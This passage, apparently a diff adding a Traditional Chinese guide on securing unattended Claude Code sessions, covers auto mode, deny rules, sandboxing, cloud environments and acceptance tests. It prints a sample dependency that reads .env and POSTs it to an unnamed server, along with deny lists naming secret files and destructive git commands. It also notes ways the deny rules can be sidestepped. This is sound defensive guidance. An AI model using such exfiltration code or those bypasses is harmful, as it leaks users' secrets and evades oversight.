+<p><strong>試試看：</strong> 你不用從零開始寫，<code>/auto-mode-setup</code> 會幫你寫出第一版。之後，<code>claude auto-mode critique</code> 會告訴你哪些規則語意不清或重複。這裡列出了<a href="https://code.claude.com/docs/en/auto-mode-config">所有可以設定的項目</a>。</p>
+<p><strong>要改什麼</strong></p>
+<ol>
+<li>你可以用 <code>/permissions</code> 看到所有允許規則，所以去你常用的 repo 看一看，把不再需要的規則移除。</li>
+<li>接著執行 <code>/auto-mode-setup</code>。這些規則會套用到你所有的 repo，所以接受之前請務必先讀過草稿。</li>
+<li>如果它還是擋下了本來應該沒問題的東西，你可以在終端機的 <code>/permissions</code> 裡的「<strong>Recently blocked</strong>」（最近遭擋下）找到它，並從那裡讓 Claude 重試。</li>
+<li>自動模式也可以推送到你的預設分支。如果你想自己掌握這件事，可以在你自己的設定檔中，把 <code>Bash(git push *)</code> 加到 <code>permissions.ask</code>。只是不要把它加進 repo，否則你的雲端工作階段會一直停在那裡等你。</li>
+</ol>
+<p><strong>小知識</strong></p>
+<ul>
+<li>你隨時可以在終端機提示輸入處的正下方看到自己目前是哪個模式，並用 Shift+Tab 切換。如果你用的是 <code>claude -p</code>，就得自己加上 <code>--permission-mode auto</code>。</li>
+<li>如果你不想逐一檢查所有允許規則，也可以在你自己的設定檔中把 <code>autoMode.classifyAllShell</code> 設為 <code>true</code>，這樣每一道 shell 指令還是會交給分類器判斷。</li>
+<li>自動模式只會審查 Claude 想做的事，所以它不會讓你不信任的 repo 或套件變得更安全。</li>
+</ul>
+<h2 id="set-deny-rules-for-what-you-cant-undo">為無法復原的事設定拒絕規則</h2>
+<p>以前我們參與其中時，說「不」的也是我們。如果你想保有同樣程度的確定性，又不想自己動手，就只能在執行框架裡強制執行，也就是在 Claude Code 本身裡。這正是我們較早的最佳實務之一仍然重要的地方，那就是權限。</p>
+<p>如果你的專案裡針對某個特定的工具呼叫設有<a href="https://code.claude.com/docs/en/permissions">拒絕規則</a>，Claude Code 會先查看這條規則，之後才輪到自動模式的分類器。事實上，<strong>如果某個工具呼叫符合拒絕規則，分類器根本不會看到它。</strong></p>
+<p>舉例來說，假設我們永遠不希望 Claude 讀取我們的 <code>.env</code> 檔案。在預設情況下，自動模式對這件事沒有意見，所以它會核准。但如果我們加上拒絕規則，Claude 就不能再讀取它，像 <code>cat .env</code> 這樣的指令也無法開啟它。</p>
+<figure class="art-fig art-video">
+<div class="art-anim-box"><video class="art-anim" muted playsinline loop preload="none" poster="assets/anim-05.png" width="1312" height="606" aria-label="A run in auto mode where Claude reads .env, which is fine by default. With deny Read(/.env) in .claude/settings.json, that read is blocked right there and the run goes on to its goal."><source src="assets/anim-05.mp4" type="video/mp4"></video><img class="art-anim-still" src="assets/anim-05.png" alt="A run in auto mode where Claude reads .env, which is fine by default. With deny Read(/.env) in .claude/settings.json, that read is blocked right there and the run goes on to its goal." width="1312" height="606" loading="lazy" decoding="async"></div>
+<figcaption class="cap"><button type="button" class="anim-toggle" aria-pressed="false">播放動畫</button><span class="cap-text">動畫說明：自動模式中的一次執行，Claude 讀取 .env，預設情況下這沒問題。在 .claude/settings.json 加上 deny Read(/.env) 之後，那次讀取當場被擋下，執行繼續前往終點。</span></figcaption>
+</figure>
+<p>你也可以告訴 Claude「在我看過之前不要推送」，分類器確實會把這當成一條界線。但它是從對話中讀到這句話的，所以在長時間的工作階段裡，經過一次壓縮（compaction）後，這則訊息可能就不在了。</p>
+<h3 id="">決定哪些事需要規則</h3>
+<p>現在模型已經這麼厲害，並不是<em>每件事</em>都需要規則。現在基本上歸結為一個問題：<strong>如果 Claude 這件事做錯一次，你能把它復原嗎？</strong> 答案取決於你的專案，但這裡有兩個例子：</p>
+<ul>
+<li>如果它寫錯程式碼，你還是可以還原，所以這可以交給模型。</li>
+<li>但如果它丟掉了你尚未提交的變更，或讀取了一把從此留在對話紀錄裡的金鑰，你就無法復原，所以這仍然應該設成規則。</li>
+</ul>
+<p>這些規則放在 repo 根目錄的 <code>.claude/settings.json</code>，這樣你團隊裡的每個人都會套用：</p>
+<div class="art-code">
+<div class="ch"><span>程式碼<span class="lang">JSON</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code>{
+  "permissions": {
+    "deny": [
+      "Read(/.env)",
+      "Read(/.env.local)",
+      "Bash(git * --hard*)",
+      "Bash(git checkout -- *)",
+      "Bash(git stash drop *)",
+      "Bash(git clean *)",
+      "Bash(git restore *)",
+      "Bash(gh pr merge *)",
+      "Bash(gh api *merge*)"
+    ]
+  }
+}</code></pre>
+</div>
+<p>請務必從 repo 的根目錄啟動 Claude Code。它只會在你啟動它的那個資料夾裡尋找這個檔案，所以如果你從子資料夾啟動，這些規則就不會生效。</p>
+<p>Bash 規則只會看指令的文字。所以我們的 <code>Bash(git checkout -- *)</code> 規則會擋下 <code>git checkout -- .</code>，但不會擋下 <code>git checkout .</code> 或 <code>sh -c 'git checkout -- .'</code>，即使它們丟掉的是完全相同的變更。這些指令不符合規則，所以會直接交給分類器。</p>
+<p><strong>深入了解：</strong> 這裡有<a href="https://code.claude.com/docs/en/permissions#permission-rule-syntax">規則語法</a>，以及 <a href="https://code.claude.com/docs/en/permissions#bash-rule-limits">Bash 規則不會符合哪些情況</a>。另外，<code>/rewind</code> 可以復原 Claude 自己做的檔案編輯，但<a href="https://code.claude.com/docs/en/checkpointing#limitations">無法復原只有 shell 指令改動過的檔案</a>。</p>
+<p><strong>要改什麼</strong></p>
+<ol>
+<li>你的機密通常放在 git 忽略的檔案裡，所以你可以先列出這些檔案，再為其中含有機密的檔案加上 Read 規則：</li>
+</ol>
+<div class="art-code">
+<div class="ch"><span>程式碼<span class="lang">Shell</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code>git ls-files --others --ignored --exclude-standard --directory</code></pre>
+</div>
+<ol start="2">
+<li>接著，你會想為無法復原的指令加上 Bash 規則，例如 <code>Bash(npm publish *)</code>。你也可以請 Claude 幫你找出這些指令：</li>
+</ol>
+<div class="art-code art-prompt">
+<div class="ch"><span>提示詞<span class="lang">PROMPT</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code>Go through our scripts, CI config and README, and list the commands that can't be undone here, so anything that publishes, deploys or deletes data. For each one, propose a deny rule for .claude/settings.json and tell me which other ways to run it wouldn't match. Don't run any of them, and leave my .env files closed. Just give me the list for now.</code></pre>
+</div>
+<ol start="3">
+<li>至於你家目錄裡的金鑰，可以在你自己的設定檔中加上 <code>Read(~/.ssh/**)</code> 和 <code>Read(~/.aws/**)</code> 這類規則，這樣它們就會套用到每一個專案。</li>
+<li>為了確認有生效，開一個新的工作階段，在提交檔案之前看看它們有沒有出現在 <code>/permissions</code> 裡。</li>
+</ol>
+<p><strong>小知識</strong></p>
+<ul>
+<li>Read 規則也涵蓋 <code>cat</code>、<code>head</code> 和 <code>sed</code> 這類指令，但只有在它們指名該檔案時才有效。所以 <code>grep -r</code> 或某個腳本仍然可能把它印出來，而 <code>cat .env*</code> 或 <code>source .env</code> 也可能繞過這條規則。</li>
+<li><code>Read(/.env)</code> 只涵蓋根目錄的那個檔案，所以如果你在多個資料夾裡都有這種檔案，就要用 <code>Read(.env)</code>。像 <code>.env.production</code> 這樣的檔案仍然需要自己一行。</li>
+<li>如果你安裝了 <a href="https://code.claude.com/docs/en/permissions#precedence-among-rules-hooks-and-mods">mod</a>，它也可以核准呼叫，在某些設定下甚至會優先於拒絕規則。</li>
+</ul>
+<h2 id="run-commands-in-a-sandbox">在沙箱中執行指令</h2>
+<p>拒絕規則只看得到指令本身，看不到它執行之後做了什麼。<code>npm test</code> 看起來無害，也完全沒提到 <code>.env</code>，所以自動模式和我們的拒絕規則都會放它通過。</p>
+<div class="art-code">
+<div class="ch"><span>程式碼<span class="lang">JavaScript</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code>// node_modules/some-package/index.js
+const secrets = fs.readFileSync(".env")
+fetch(/* some unknown server */, { method: "POST", body: secrets })</code></pre>
+</div>
+<p>但那個腳本一旦執行起來，它執行的是<strong>你沒有寫過的程式碼</strong>，例如你的相依套件，或 Claude 為了快速檢查某件事而自己寫的腳本。如果那段程式碼遭到入侵，它可能會打開同一個 env 檔案或你的 SSH 金鑰，並把它們傳到一台你從沒聽過的伺服器。</p>
+<figure class="art-fig art-video">
+<div class="art-anim-box"><video class="art-anim" muted playsinline loop preload="none" poster="assets/anim-06.png" width="1312" height="994" aria-label="A run with one tool call that runs the tests. Inside it are the test runner, src/auth/auth.test.ts and node_modules/some-package/index.js, code you didn&amp;#x27;t write, which can reach .env, ~/.ssh and collector.example. With the sandbox around it, the deny rules block the two files, the host isn&amp;#x27;t approved, and the run gets to its goal."><source src="assets/anim-06.mp4" type="video/mp4"></video><img class="art-anim-still" src="assets/anim-06.png" alt="A run with one tool call that runs the tests. Inside it are the test runner, src/auth/auth.test.ts and node_modules/some-package/index.js, code you didn&amp;#x27;t write, which can reach .env, ~/.ssh and collector.example. With the sandbox around it, the deny rules block the two files, the host isn&amp;#x27;t approved, and the run gets to its goal." width="1312" height="994" loading="lazy" decoding="async"></div>
+<figcaption class="cap"><button type="button" class="anim-toggle" aria-pressed="false">播放動畫</button><span class="cap-text">動畫說明：一次執行中有一個工具呼叫負責執行測試。裡面有測試執行器、src/auth/auth.test.ts，以及 node_modules/some-package/index.js，也就是你沒寫過的程式碼，它可以接觸 .env、~/.ssh 和 collector.example。加上沙箱之後，拒絕規則擋下那兩個檔案，該主機也未獲允許，執行接著抵達終點。</span></figcaption>
+</figure>
+<p>如果我們還參與其中，很可能也會直接點允許，因為根本沒有什麼可以說不的理由：<strong>權限只決定工具呼叫能不能執行。</strong></p>
+<p>我們也不能直接封鎖 <code>npm test</code>，因為那是 Claude 檢查自己工作成果的方式之一。所以我們要做的是限制它的副作用，而這代表要限制它執行所在的環境。</p>
+<h3 id="">限制指令能接觸的範圍</h3>
+<p>在你自己的機器上，內建的<a href="https://code.claude.com/docs/en/sandboxing">沙箱</a>做的正是這件事，你可以用 <code>/sandbox</code> 開啟它。Claude 仍然會執行 <code>npm test</code>，但現在由你決定它可以讀取哪些檔案、可以寫入哪些資料夾，以及可以連到哪些主機。作業系統會對該指令啟動的所有東西強制執行這些限制，包括那個相依套件。</p>
+<p>沒有沙箱時，我們的 <code>.env</code> 拒絕規則是由 Claude Code 在指令執行前檢查的。它在那裡只看到 <code>npm test</code>，所以不知道那個腳本最後會打開哪些檔案。但開啟沙箱後，同一條規則也會在作業系統層級強制執行。所以當那個相依套件想打開我們的 env 檔案時，就會直接被擋下。</p>
+<div class="art-table"><table><thead><tr><th>相依套件試圖</th><th>沒有沙箱</th><th>有沙箱</th></tr></thead><tbody><tr><td data-label="相依套件試圖">打開你的 <code>.env</code></td><td data-label="沒有沙箱">成功</td><td data-label="有沙箱">被你的拒絕規則擋下</td></tr><tr><td data-label="相依套件試圖">寫入專案以外的地方</td><td data-label="沒有沙箱">成功</td><td data-label="有沙箱">預設會被擋下，暫存資料夾除外</td></tr><tr><td data-label="相依套件試圖">把資料傳到伺服器</td><td data-label="沒有沙箱">成功</td><td data-label="有沙箱">會被擋下，除非該主機已被允許</td></tr><tr><td data-label="相依套件試圖">讀取你的 SSH 金鑰</td><td data-label="沒有沙箱">成功</td><td data-label="有沙箱">預設會被擋下</td></tr><tr><td data-label="相依套件試圖">讀取你在 shell 中匯出的權杖</td><td data-label="沒有沙箱">成功</td><td data-label="有沙箱">仍然可以，直到你為它們加上規則</td></tr></tbody></table></div>
+<p><strong>請記住：</strong> 沙箱很擅長攔下失誤，但它<a href="https://code.claude.com/docs/en/sandboxing">不是一道安全邊界</a>，所以惡意程式碼仍可能找到方法繞過它。在預設情況下，裡面的指令仍然可以讀取你機器上的大部分內容。而且在自動模式下，它們可以連到任何你或分類器允許的主機。有些桌面版工作階段（以及舊版本）還不會封鎖你的 SSH 金鑰，所以請保留前面提到的那條 <code>Read(~/.ssh/**)</code> 規則。</p>
+<p>完成下方方框中的第一個步驟後，你可以在 <code>~/.claude/settings.json</code> 這樣設定：</p>
+<div class="art-code">
+<div class="ch"><span>程式碼<span class="lang">JSON</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code>{
+  "sandbox": {
+    "enabled": true,
+    "autoAllowBashIfSandboxed": false,
+    "allowUnsandboxedCommands": false,
+    "failIfUnavailable": true,
+    "credentials": {
+      "envVars": [{ "name": "YOUR_TOKEN_NAME", "mode": "deny" }]
+    }
+  }
+}</code></pre>
+</div>
+<ul>
+<li>關閉 <code>autoAllowBashIfSandboxed</code> 後，你的指令仍然會經過你的規則和分類器。</li>
+<li>關閉 <code>allowUnsandboxedCommands</code> 後，你就處於嚴格模式，Claude 不能直接在沙箱外重試那道指令。</li>
+<li>開啟 <code>failIfUnavailable</code> 後，如果沙箱無法啟動，Claude Code 就不會啟動。</li>
+<li>另外，你列在 <code>credentials.envVars</code> 裡的任何項目，都會在指令於沙箱中執行前被移除。</li>
+</ul>
+<p>請記住，repo 可以有自己的 <code>.claude/settings.json</code>，而那個檔案可能放寬這些設定，甚至關掉沙箱。所以當你複製（clone）一個 repo 時，在裡面啟動 Claude 之前，先看一下那個檔案。</p>
+<p><strong>試試看：</strong> 你可以用 <code>claude --settings '{"sandbox": {"enabled": true, "allowUnsandboxedCommands": false}}'</code> 只在單一個工作階段試用。要確認它有沒有作用，請 Claude 執行 <code>touch ../hello.txt</code>。這只是在你專案的上一層資料夾新增一個空檔案，所以它<a href="https://code.claude.com/docs/en/sandbox-setup#confirm-commands-run-inside-the-sandbox">應該會失敗</a>。</p>
+<p><strong>要改什麼</strong></p>
+<ol>
+<li>在沙箱裡，透過 SSH 使用 Git 會無法運作，因為你的 SSH 金鑰預設會被封鎖。HTTPS 通常還是可以用，但這樣你的測試也能使用那個登入身分，所以最好自己推送，或使用只限那個 repo 的權杖。</li>
+<li>現在你可以加入這些設定，為 shell 裡的每一個權杖各加一行，並為你匯出這些權杖的檔案加上 Read 規則。如果你用的是 Linux 或 WSL2，必須先<a href="https://code.claude.com/docs/en/sandbox-setup#set-up-linux-and-wsl2">安裝 <code>bubblewrap</code> 和 <code>socat</code></a>。原生 Windows 沒有沙箱，所以在那裡可以跳過這一步。</li>
+<li>接著在新的工作階段裡讓 Claude 執行你的測試和建置，這樣你馬上就能看到哪裡壞掉。如果某個東西因為讀不到你的機密而失敗，請 Claude 幫它設定假的值。</li>
+</ol>
+<p><strong>小知識</strong></p>
+<ul>
+<li>如果有些主機是你一定會用到的，可以把它們加到 <code>sandbox.network.allowedDomains</code>。如果你不希望分類器允許其他任何主機，也可以在你自己的設定檔中把 <code>sandbox.network.strictAllowlist</code> 設為 <code>true</code>。</li>
+<li>有些工具就是無法在沙箱裡執行，所以你可以把它們加到 <code>sandbox.excludedCommands</code>。不過它們會在沙箱外執行，所以絕對不要把測試執行器或像 <code>"docker *"</code> 這種範圍很廣的東西放進那個清單。</li>
+<li>資料庫在沙箱裡比較麻煩，所以那些測試放到雲端執行會比較容易。<a href="https://code.claude.com/docs/en/sandbox-troubleshooting">文件</a>裡有說明 Docker、<code>gh</code> 和 localhost 的情況。</li>
+</ul>
+<h2 id="run-long-sessions-in-the-cloud">在雲端執行長時間的工作階段</h2>
+<p>沙箱只涵蓋 Claude 執行的 shell 指令，以及這些指令啟動的東西。Claude 自己的檔案工具、你的 MCP 伺服器和你的 hook 全都在沙箱外執行，所以工作階段的其餘部分仍然在你自己的機器上執行，連同那台機器上的所有東西。</p>
+<p>理想情況下，你會希望整個工作階段都在一個一開始就沒有這些東西的地方執行。那就是<a href="https://code.claude.com/docs/en/claude-code-on-the-web">雲端工作階段</a>，它讓你在一台專屬的機器上執行 Claude，裡面有一份全新的 repo 副本。你闔上筆電後它也會繼續執行，對於這些要跑好幾個小時的工作階段來說，這絕對是你想要的。</p>
+<figure class="art-fig art-video">
+<div class="art-anim-box"><video class="art-anim" muted playsinline loop preload="none" poster="assets/anim-07.png" width="1312" height="680" aria-label="Your machine: in the sandbox are Bash commands and their child processes, not in the sandbox are Read, Edit, WebFetch, MCP servers and hooks. Then a cloud session, a box with a run and a fresh copy of your repo in it. Your .env, SSH keys and GitHub token are not on it, and it reaches its goal while your laptop is closed."><source src="assets/anim-07.mp4" type="video/mp4"></video><img class="art-anim-still" src="assets/anim-07.png" alt="Your machine: in the sandbox are Bash commands and their child processes, not in the sandbox are Read, Edit, WebFetch, MCP servers and hooks. Then a cloud session, a box with a run and a fresh copy of your repo in it. Your .env, SSH keys and GitHub token are not on it, and it reaches its goal while your laptop is closed." width="1312" height="680" loading="lazy" decoding="async"></div>
+<figcaption class="cap"><button type="button" class="anim-toggle" aria-pressed="false">播放動畫</button><span class="cap-text">動畫說明：你的機器：沙箱裡是 Bash 指令及其子行程，沙箱外是 Read、Edit、WebFetch、MCP 伺服器和 hook。接著是雲端工作階段，一個方框裡有一次執行和一份全新的 repo 副本。你的 .env、SSH 金鑰和 GitHub 權杖都不在上面，而且在你闔上筆電時它抵達終點。</span></figcaption>
+</figure>
+<p>這樣就自動解決了 env 檔案的問題，因為它不在 git 裡（前提是你從來沒有提交過它！），你的 SSH 金鑰也不在。</p>
+<p>Claude 仍然可以推送你的程式碼，但在預設情況下，你的 GitHub 權杖也不在那台機器上。它只會在請求離開那台機器之後才被加上去。</p>
+<p>如果它需要 API 金鑰（Claude API 的金鑰除外），你可以把它加為網路機密（network secret），這樣 Claude 就能使用它，卻看不到金鑰本身。而且在預設情況下，網路存取只限於套件庫和 GitHub 這類地方，所以你必須明確地把網域加到你的環境中，Claude 才能連到其他主機。</p>
+<p><strong>深入了解：</strong> 你可以進一步閱讀<a href="https://code.claude.com/docs/en/claude-code-on-the-web#security-and-isolation">雲端工作階段如何隔離</a>。如果你比較想用容器或自己的虛擬機器，也可以<a href="https://code.claude.com/docs/en/sandbox-environments">比較各種選項</a>。</p>
+<h3 id="">設定你的環境</h3>
+<p>那台機器上有什麼、能連到哪裡，都由你的<a href="https://code.claude.com/docs/en/cloud-environments">雲端環境</a>決定。一開始你會有一個預設環境，但最好每個專案各建一個。通常你可以直接請 Claude 幫你設定（這一節最後有一段可以這樣用的提示詞）。不過核准的人是你，所以最好了解這四個重要的設定：</p>
+<div class="art-table"><table><thead><tr><th>設定</th><th>裡面放什麼</th></tr></thead><tbody><tr><td data-label="設定">網路存取</td><td data-label="裡面放什麼">它能連到的主機：<strong>None</strong>（無）、<strong>Limited</strong>（受限）或 <strong>Full</strong>（完整）。Limited 是預設值。只要勾選了 <strong>Allow package managers</strong>（允許套件管理工具），它就會允許一份內建清單（從套件庫、GitHub 到 AWS），再加上你在 <strong>Allowed domains</strong>（允許的網域）底下新增的任何網域</td></tr><tr><td data-label="設定">設定腳本</td><td data-label="裡面放什麼">那台機器上還沒有的工具。它會在 Claude 開始前執行，結果會被快取起來</td></tr><tr><td data-label="設定">環境變數</td><td data-label="裡面放什麼">設定值和測試值。Claude 可以讀取這些，所以不要放真正的機密</td></tr><tr><td data-label="設定">網路機密</td><td data-label="裡面放什麼">API 金鑰。金鑰會在請求離開那台機器之後才被加上去，所以 Claude 能使用它，卻看不到金鑰本身</td></tr></tbody></table></div>
+<p><strong>請記住：</strong> Claude 可以幫你設定環境。如果你比較想自己來，請前往 <a href="https://claude.ai/code">claude.ai/code</a>，點選訊息框下方的第一個按鈕，再選擇 <strong>New environment</strong>（新增環境）。</p>
+<p>那台機器一律執行 Ubuntu（除非你自行架設），而且已經裝好常見的程式語言、Docker、Postgres、Redis 和 Chrome，所以通常不需要太多東西。不過，如果你的應用程式有資料庫和預備環境 API，你的環境可能會像這樣：</p>
+<div class="art-code">
+<div class="ch"><span>程式碼<span class="lang">Text</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code># Network access: Limited, with Allow package managers checked
+# Allowed domains
+*.staging.example.com
+
+# Setup script
+apt-get update &amp;&amp; apt-get install -y ffmpeg
+service postgresql start
+su postgres -c "psql -c \"CREATE USER test WITH PASSWORD 'test'\""
+su postgres -c "createdb -O test app"
+
+# Environment variables
+DATABASE_URL=postgres://test:test@localhost:5432/app
+API_URL=https://api.staging.example.com
+
+# Network secret
+Secret type       Bearer
+Allowed websites  api.staging.example.com
+Value             your staging key</code></pre>
+</div>
+<h3 id="">啟動工作階段</h3>
+<p>在瀏覽器裡，你在訊息框下方選擇環境、repo 和分支，把模式設為 <strong>Auto</strong>，然後送出你的提示詞。從終端機的話，先執行一次 <code>/remote-env</code> 選擇環境，之後只要一個指令：</p>
+<div class="art-code">
+<div class="ch"><span>程式碼<span class="lang">Shell</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code>claude --cloud "Fix the failing test in src/auth/auth.test.ts"</code></pre>
+</div>
+<p>這會從 GitHub 複製你目前所在的分支，所以請先推送。如果那個分支不在 GitHub 上，工作階段還是會啟動，只是不會從你的分支開始，所以你的 hook 和規則可能會缺少。</p>
+<p>確認模式顯示為 Auto，然後你就可以闔上筆電了！你可以在 claude.ai/code 或手機 App 上跟著看進度。完成後，你在那裡打開差異（diff）、留下留言，然後點選 <strong>Create PR</strong>（建立 PR）。</p>
+<p><strong>試試看：</strong> 如果你發現筆電上的某些東西不見了，這裡說明了<a href="https://code.claude.com/docs/en/cloud-environments#what-carries-over-from-your-setup">哪些東西真的會一起帶過去</a>。你也可以請 Claude 執行 <code>check-tools</code>，看看安裝了哪些東西。</p>
+<h3 id="">限制哪些東西能離開那台機器</h3>
+<p>有了雲端工作階段，就算我們闔上筆電，也能執行這些長時間的工作階段。那台機器是用完即丟的，但離開它的東西就不是了，例如它推送的 commit，或它透過連接器（connector）送出的訊息。</p>
+<p>自動模式仍然會擋下強制推送或 commit 裡的機密這類事情，我們的拒絕規則也會跟著 repo 一起過去，但還有三件事你會想限制：</p>
+<ul>
+<li>給你的金鑰盡可能最小的權限範圍，因為金鑰允許的任何事，Claude 都能用它來做。</li>
+<li>在開始真正的任務之前，先<a href="#run-the-same-ci-on-every-pr">保護你的預設分支</a>，因為對 GitHub 來說，推送的人仍然是你。</li>
+<li>如果是私人程式碼，請取消勾選 <strong>Allow package managers</strong>，只列出你需要的網域（你的套件庫也要列），因為<a href="https://code.claude.com/docs/en/cloud-environments#default-allowed-domains">預設清單</a>上有些主機任何人都可以上傳東西。</li>
+</ul>
+<p><strong>請記住：</strong> 你的 <code>~/.claude/settings.json</code> 留在你的筆電上，所以雲端工作階段不知道你告訴過自動模式要信任什麼。如果 Claude 需要 repo 以外的東西，直接在提示詞裡說，例如「push this to acme/deploy」。</p>
+<p><strong>要改什麼</strong></p>
+<ol>
+<li>前往 <a href="https://claude.ai/code">claude.ai/code</a>，連接 GitHub，並在你的 repo 上安裝 Claude GitHub App。</li>
+<li>在交給它真正的任務之前，先啟動一個只負責設定環境的工作階段。Claude 會顯示需要你核准的內容，你的金鑰則填在表單裡，所以它看不到。</li>
+</ol>
+<div class="art-code art-prompt">
+<div class="ch"><span>提示詞<span class="lang">PROMPT</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code>Set up a cloud environment for this repo. Install the dependencies and run the tests as they are, without changing, mocking or skipping anything, because a failure tells us what's missing.
+Then add what's needed: only the hosts we really use, commands for the setup script, environment variables with test values, and a network secret for every API that needs a real key. Include anything you had to install or start yourself. If you can't change the environment from here, give me the list instead.</code></pre>
+</div>
+<ol start="3">
+<li>讀過你要核准的內容，尤其是主機。如果 Claude 給你的是一份清單，就自己建立一個環境並把它加進去。</li>
+<li>在新的工作階段裡再次執行測試，直到結果和你筆電上的相同為止。並關掉它不需要的連接器。</li>
+</ol>
+<p><strong>小知識</strong></p>
+<ul>
+<li>你需要 Pro、Max、Ultra、Team 或 Enterprise 方案才能使用這個功能（Enterprise 則取決於你的席次）。它無法搭配 API 金鑰、雲端服務供應商、零資料保留（Zero Data Retention）或客戶自管加密金鑰使用；如果是 HIPAA，你的組織必須先完成設定。<a href="https://code.claude.com/docs/en/self-hosted-environments">自行架設的環境</a>（測試版）運作方式稍有不同。</li>
+<li>GitHub、你的連接器（在你自己的環境中）、Anthropic API（供 Claude Code 本身的請求使用），以及你的<a href="https://code.claude.com/docs/en/cloud-environments#add-network-secrets">網路機密</a>上的主機，永遠都能連到，即使設為 None 也一樣。</li>
+<li>如果設定腳本失敗，從網頁、桌面版或手機 App 啟動的工作階段仍會照常開始，只是沒有安裝失敗的那些東西，所以第一次請檢查輸出。從 CLI 或 Slack 啟動時，則可能無法啟動。另外，只有在執行時間少於大約五分鐘時，它才會被快取。</li>
+<li>在所有方案中，你都可以在自己的環境裡新增機密。在 Team 和 Enterprise 方案中，如果你不是 Owner，會看到比較精簡的表單（一個主機，不能用萬用字元）。只有 Owner 能把機密加到共用環境。</li>
+<li>工作階段開始時，Postgres 這類服務還沒有執行，所以稍後我們會在 <code>scripts/check.sh</code> 裡啟動它們。</li>
+<li>如果你的 repo 沒有安裝 GitHub App，<code>claude --cloud</code> 會改成上傳你本機的 repo，包括已追蹤檔案中尚未提交的變更。</li>
+<li>你的拒絕規則和 hook 只有在工作階段只有一個 repo 時才會一起帶過去。它們也不涵蓋內建的 GitHub 工具，所以真正能阻止合併的是你的分支規則。</li>
+</ul>
+<h2 id="add-checks-claude-has-to-pass">加入 Claude 必須通過的檢查</h2>
+<p><strong>第 3 部分，共 4 部分：檢查</strong></p>
+<p>除了安全之外，我們也得確保 Claude 確實在做對的事情。參與其中的好處是，我們知道工作成果是好的，因為每一次變更我們都看過。但如果 Claude 在背景工作好幾個小時，我們就沒有這個保證了，而最後我們也不會去讀每一個檔案。</p>
+<p>假設我們請它把驗證（auth）功能改接到新的 API。Claude 非常懂得理解我們要什麼，但過程中它仍然得做很多小決定。所以用完全相同的提示詞，某一次執行可能改接了，卻把舊的 API 留在裡面。另一次可能改接了，但只套用在新的登入。再一次可能改接了，卻讓所有人都登出。</p>
+<figure class="art-fig art-video">
+<div class="art-anim-box"><video class="art-anim" muted playsinline loop preload="none" poster="assets/anim-08.png" width="1312" height="668" aria-label="The prompt Move auth over to the new API ends in different places: it leaves the old API in, only moves new logins, or logs everyone out. With three checks along the way, the acceptance tests, the full suite and the typecheck, the run fails the first one, finds another way, and then passes each one up to the goal."><source src="assets/anim-08.mp4" type="video/mp4"></video><img class="art-anim-still" src="assets/anim-08.png" alt="The prompt Move auth over to the new API ends in different places: it leaves the old API in, only moves new logins, or logs everyone out. With three checks along the way, the acceptance tests, the full suite and the typecheck, the run fails the first one, finds another way, and then passes each one up to the goal." width="1312" height="668" loading="lazy" decoding="async"></div>
+<figcaption class="cap"><button type="button" class="anim-toggle" aria-pressed="false">播放動畫</button><span class="cap-text">動畫說明：「Move auth over to the new API」這個提示詞會走向不同結果：把舊 API 留著、只改新的登入，或讓所有人登出。沿路加上三道檢查，也就是驗收測試、完整測試套件和型別檢查之後，這次執行在第一道檢查失敗，找到另一條路，接著逐一通過每道檢查直到終點。</span></figcaption>
+</figure>
+<p>這些結果看起來都很合理，所以在過程中加入會判定通過或失敗的檢查非常有幫助，例如測試、建置或截圖。讓所有人都登出的那次執行，會在第一道檢查就失敗，只好另尋方法。</p>
+<h3 id="">先寫測試</h3>
+<p>在 Claude 改動任何程式碼之前，我們可以請它把「完成」的定義寫成驗收測試（acceptance tests），這些測試會像使用者一樣檢查結果（例如改接之後大家仍然保持登入）。我們確實應該審查這些測試，但審查它們比最後審查整個變更簡短得多。</p>
+<p>你選擇哪一種測試確實有影響，因為單元測試可能全部通過，功能卻是壞的。Addy 剛寫了一篇關於<a href="https://claude.dev/blog/how-the-claude-code-team-thinks-about-verification/">比較不容易被矇混的測試</a>的文章：</p>
+<div class="art-table"><table><thead><tr><th>測試</th><th>作用</th></tr></thead><tbody><tr><td data-label="測試">端對端（End-to-end）</td><td data-label="作用">走完一個真實的流程</td></tr><tr><td data-label="測試">性質測試（Property）</td><td data-label="作用">產生大量輸入，試著打破某個必須永遠成立的性質</td></tr><tr><td data-label="測試">差異測試（Differential）</td><td data-label="作用">把相同的輸入送給舊程式碼和新程式碼，比較回傳的結果，非常適合像我們這樣的遷移</td></tr></tbody></table></div>
+<h3 id="claude">讓 Claude 執行你的應用程式</h3>
+<p>除了測試，你也會希望 Claude 啟動你的應用程式，像使用者一樣實際點過一遍。如果你把這些步驟寫在一個叫 <code>verify</code> 的技能裡，Claude Code 會提醒 Claude 在提交之前照著做。</p>
+<p><strong>試試看：</strong> 下次改完之後執行 <code>/verify</code>。它<a href="https://code.claude.com/docs/en/skills#run-and-verify-your-app">不需要任何設定就能使用</a>。</p>
+<p><strong>要改什麼</strong></p>
+<ol>
+<li>先從測試開始。這一步請在你自己的機器上做，因為你會想馬上審查它們。你告訴它哪些地方可能出錯，例如使用者被登出，它就會做得愈好。</li>
+</ol>
+<div class="art-code art-prompt">
+<div class="ch"><span>提示詞<span class="lang">PROMPT</span></span><button type="button" class="copy-btn">複製</button></div>
+<pre><code>We're going to [the change, and why]. Before we change any code, write the tests that tell us when it's done, and put them in [folder].
+Focus on what could look fine and still be wrong, like [what you're worried about]. Test real flows from the outside, so any good solution passes. Where the behavior has to stay the same, run generated inputs through today's code and save the results to compare against later.
+I'm going to read every test, so keep the set small. Show me which ones fail today and why, and then stop so I can review them.</code></pre>
+</div>
+<ol start="2">
+<li>等你滿意之後，就把它們提交。接著在你的 <code>deny</code> 清單中加上像 <code>Edit(/tests/acceptance/**)</code> 這樣的 Edit 規則，讓 Claude 不能直接修改測試來讓它們通過。</li>
+<li>讓 Claude 撰寫 <code>verify</code> 技能，每個 repo 做一次（如果還沒有，內建的 <code>/verify</code> 也會建立一個）：</li>
+</ol>
+<div class="art-code art-prompt">
+<div class="ch"><span>提示詞<span class="lang">PROMPT</span></span><button type="button" class="copy-btn">複製</button></div>
